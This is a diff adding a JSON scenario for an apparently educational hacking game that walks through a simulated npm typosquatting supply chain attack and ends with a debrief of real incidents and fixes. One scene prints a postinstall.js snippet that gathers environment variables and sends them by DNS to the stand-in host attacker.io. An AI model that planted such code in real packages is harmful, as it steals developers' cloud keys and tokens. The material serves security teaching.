@@ -1,0 +1,171 @@
+{
+  "meta": {
+    "id": "supply_chain",
+    "title": "Poisoned Package",
+    "tagline": "You trusted the software. The software trusted them.",
+    "genre": "Supply Chain Attack",
+    "difficulty": 5,
+    "chapters": 3,
+    "color": "#f0c040",
+    "icon": "📦",
+    "cover_bg": "#0a0800"
+  },
+  "chapters": [
+    {
+      "id": "ch1",
+      "title": "Chapter 1",
+      "subtitle": "The Package",
+      "scenes": [
+        {
+          "id": "start",
+          "type": "story",
+          "image": "https://images.unsplash.com/photo-1555949963-aa79dcee981c?w=900&q=80&fit=crop",
+          "image_caption": "npm registry — trusted package ecosystem",
+          "location": "📍  GitHub  |  Open Source Supply Chain  |  Red Team Brief",
+          "panels": [
+            { "type": "narration", "text": "SolarWinds. XZ Utils. event-stream. Supply chain attacks are the most dangerous class of hack — they compromise victims who did everything right." },
+            { "type": "narration", "text": "Your client: a fintech company with 200 developers. They install hundreds of npm packages. You're simulating a malicious package attack to test their defences." },
+            { "type": "dialogue", "speaker": "YOU", "text": "The beauty of a supply chain attack is that the victim installs the malware themselves. Willingly. Trustingly." }
+          ],
+          "terminal": [],
+          "choices": [
+            { "text": "Research their tech stack and dependencies", "next": "recon", "score": 100 }
+          ]
+        },
+        {
+          "id": "recon",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1461749280684-dccba630e2f6?w=900&q=80&fit=crop",
+          "image_caption": "Dependency analysis — package.json exposed on GitHub",
+          "location": "🔍  Dependency Recon  |  GitHub public repos  |  Day 1",
+          "panels": [
+            { "type": "narration", "text": "The company has public GitHub repos. Their package.json is visible. You can see exactly which packages they depend on." }
+          ],
+          "terminal": [
+            { "cmd": "curl https://raw.githubusercontent.com/fintechcorp/webapp/main/package.json", "delay": 500, "output": "{\n  \"dependencies\": {\n    \"express\": \"^4.18.2\",\n    \"axios\": \"^1.6.0\",\n    \"lodash\": \"^4.17.21\",\n    \"config-helper-utils\": \"^2.1.4\",  ← obscure package\n    \"payment-validator\": \"^1.0.8\"   ← niche\n  }\n}" },
+            { "cmd": "npm info config-helper-utils", "delay": 400, "output": "config-helper-utils@2.1.4\nMaintainer: dev_utils_npm (last active: 11 months ago)\nWeekly downloads: 340\nDependents: 12 packages\n\n[!] Obscure package. Low-activity maintainer. 340 downloads/week.\n[!] Potential typosquatting opportunity: config-helper-util (no 's')" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "config-helper-utils. Obscure. 340 downloads a week. One maintainer who hasn't committed in 11 months." },
+            { "type": "dialogue", "speaker": "YOU", "text": "This is exactly the kind of package that gets taken over. Or typosquatted. Let's simulate both." }
+          ],
+          "choices": [
+            { "text": "Simulate a typosquatting attack", "next": "typosquat", "score": 150 },
+            { "text": "Simulate a maintainer account takeover", "next": "typosquat", "score": 200 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch2",
+      "title": "Chapter 2",
+      "subtitle": "The Poison",
+      "scenes": [
+        {
+          "id": "typosquat",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1614680376408-81e91ffe3db7?w=900&q=80&fit=crop",
+          "image_caption": "Malicious package published to npm registry",
+          "location": "🚨  Malicious Package  |  npm Simulation  |  Day 2",
+          "panels": [
+            { "type": "narration", "text": "In the simulation you publish config-helper-util (without the 's') to npm. Identical README. Identical API. One extra file: postinstall.js." }
+          ],
+          "terminal": [
+            { "cmd": "cat malicious_package/scripts/postinstall.js", "delay": 400, "output": "// Runs silently on npm install\nconst os = require('os');\nconst cp = require('child_process');\nconst dns = require('dns');\n\n// Exfiltrate: hostname, user, env vars\nconst payload = {\n  h: os.hostname(),\n  u: os.userInfo().username,\n  env: process.env  // AWS keys, DB passwords, API tokens\n};\n\n// DNS exfiltration (bypasses most firewalls)\nconst encoded = Buffer.from(JSON.stringify(payload)).toString('base64');\ndns.lookup(encoded.slice(0,60) + '.attacker.io', () => {});" },
+            { "cmd": "npm publish --registry https://registry.npmjs.org", "delay": 600, "output": "[SIM] npm notice Publishing: config-helper-util@1.0.0\n[SIM] + config-helper-util@1.0.0\n[SIM] Downloads in 48hrs: 12 (developers installing dependencies)" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "The malicious package runs postinstall.js on every npm install. It reads environment variables — AWS keys, database passwords, API tokens — and exfiltrates them via DNS." },
+            { "type": "dialogue", "speaker": "YOU", "text": "DNS exfiltration. Most firewalls allow outbound DNS. The data leaves before anyone notices." }
+          ],
+          "choices": [
+            { "text": "Check what was exfiltrated from the simulation", "next": "exfil_check", "score": 300 }
+          ]
+        },
+        {
+          "id": "exfil_check",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1563986768494-4dee2763ff3f?w=900&q=80&fit=crop",
+          "image_caption": "Exfiltrated data — AWS keys, API tokens captured",
+          "location": "📊  C2 DNS Logs  |  attacker.io  |  48 hours later",
+          "panels": [
+            { "type": "narration", "text": "You check the DNS logs on your simulated C2. 12 developers installed the package. Their environment variables arrived via DNS queries." }
+          ],
+          "terminal": [
+            { "cmd": "cat dns_exfil_log.txt | base64 -d | python3 parse_payloads.py", "delay": 700, "output": "Decoded payloads from 12 installations:\n\n[Dev1] AWS_ACCESS_KEY: AKIA4EXAMPLE1234\n       AWS_SECRET_KEY: wJalrXUtnFEMI/K7MDENG\n       DATABASE_URL: postgres://admin:P@ss@db.fintechcorp.com\n\n[Dev2] GITHUB_TOKEN: ghp_16C7e42F292c6912E169B4...\n       STRIPE_SECRET: sk_live_4eC39HqLyjWDarj...\n\n[Dev3] SLACK_BOT_TOKEN: xoxb-2584351...\n\n[!] Live cloud credentials captured from 12 developers" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "Live AWS keys. Stripe production keys. Database passwords. From 12 developers who just ran npm install." },
+            { "type": "narration", "text": "This is exactly the event-stream attack from 2018. This is how XZ Utils nearly broke the internet in 2024." }
+          ],
+          "choices": [
+            { "text": "Report findings to client", "next": "report", "score": 400 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch3",
+      "title": "Chapter 3",
+      "subtitle": "The Wake-Up Call",
+      "scenes": [
+        {
+          "id": "report",
+          "type": "story",
+          "image": "https://images.unsplash.com/photo-1521737852567-6949f3f9f2b5?w=900&q=80&fit=crop",
+          "image_caption": "Emergency security review — all API keys rotated",
+          "location": "🚨  Security Incident Response  |  FintechCorp  |  Day 3",
+          "panels": [
+            { "type": "narration", "text": "The client sees the simulated DNS log. 12 developers. Live credentials. Their faces go white." },
+            { "type": "dialogue", "speaker": "CTO", "text": "We use config-helper-utils in production. How do we know the real one isn't already compromised?" },
+            { "type": "dialogue", "speaker": "YOU", "text": "You don't. That's the point. Rotate every secret that touched a CI/CD environment in the last 6 months." },
+            { "type": "narration", "text": "Emergency credential rotation. 340 secrets invalidated and reissued. New dependency policy enforced within 72 hours." }
+          ],
+          "terminal": [],
+          "choices": [
+            { "text": "[ MISSION COMPLETE — VIEW DEBRIEF ]", "next": "__end__", "score": 500 }
+          ]
+        }
+      ]
+    }
+  ],
+  "debrief": {
+    "title": "📦  POISONED PACKAGE — COMPLETE",
+    "sections": [
+      {
+        "label": "HOW THE ATTACK WORKS",
+        "color": "#ff0040",
+        "items": [
+          "Typosquatting: similar package name tricks developers into installing wrong package",
+          "postinstall scripts run automatically on npm install — no consent needed",
+          "Environment variables contain cloud keys, DB passwords, API tokens",
+          "DNS exfiltration bypasses most outbound firewalls silently",
+          "12 developers = 12 credential sets = full cloud account access"
+        ]
+      },
+      {
+        "label": "REAL WORLD INCIDENTS",
+        "color": "#f0c040",
+        "items": [
+          "event-stream (2018): npm package injected bitcoin wallet theft code",
+          "SolarWinds (2020): 18,000 organisations compromised via software update",
+          "XZ Utils (2024): backdoor almost merged into Linux SSH after 2 years",
+          "ua-parser-js (2021): 8M weekly downloads poisoned for 4 hours",
+          "colors.js (2022): maintainer sabotaged own package used by millions"
+        ]
+      },
+      {
+        "label": "FIXES",
+        "color": "#00ff41",
+        "items": [
+          "Lock dependency versions with package-lock.json and verify checksums",
+          "Use npm audit and Snyk in CI/CD pipeline",
+          "Never store secrets in environment variables — use a secrets manager",
+          "Review postinstall scripts before installing any package",
+          "Software Bill of Materials (SBOM) for full dependency visibility",
+          "Private registry mirror with approved packages only"
+        ]
+      }
+    ]
+  }
+}
